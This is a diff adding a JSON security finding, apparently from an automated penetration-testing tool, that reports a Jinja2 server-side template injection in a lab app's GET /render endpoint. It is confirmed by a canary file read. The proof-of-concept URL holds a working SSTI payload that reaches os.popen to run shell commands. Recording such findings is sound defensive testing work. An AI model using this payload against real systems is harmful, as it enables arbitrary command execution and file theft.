@@ -1,0 +1,43 @@
+{
+  "id": "20261212-153000-a1b2-007",
+  "class": "ssti",
+  "title": "Jinja2 SSTI in GET /render name parameter reads files",
+  "severity": "critical",
+  "cwe": "CWE-1336",
+  "location": {
+    "file": "app/app.py",
+    "line": 258,
+    "route": "GET /render"
+  },
+  "poc": {
+    "requests": [
+      {
+        "method": "GET",
+        "url": "http://zt-target:5000/render?name=%7B%7Bcycler.__init__.__globals__.os.popen(%27cat%20%2Ftmp%2Fzt_ssti_flag.txt%27).read()%7D%7D",
+        "headers": {
+          "User-Agent": [
+            "zerotrust-attacker/0.x"
+          ],
+          "Accept": [
+            "*/*"
+          ]
+        }
+      }
+    ]
+  },
+  "confirmation": {
+    "verdict": "confirmed",
+    "evidence": [
+      {
+        "kind": "canary",
+        "description": "canary planted as /tmp/zt_ssti_flag.txt surfaced in the response to PoC request 0",
+        "proxy_log_ref": "px-000096"
+      },
+      {
+        "kind": "replay",
+        "description": "reproduced on a freshly reset and re-seeded target, confirmed by the canary oracle"
+      }
+    ]
+  },
+  "specialist": "exploit-ssti"
+}
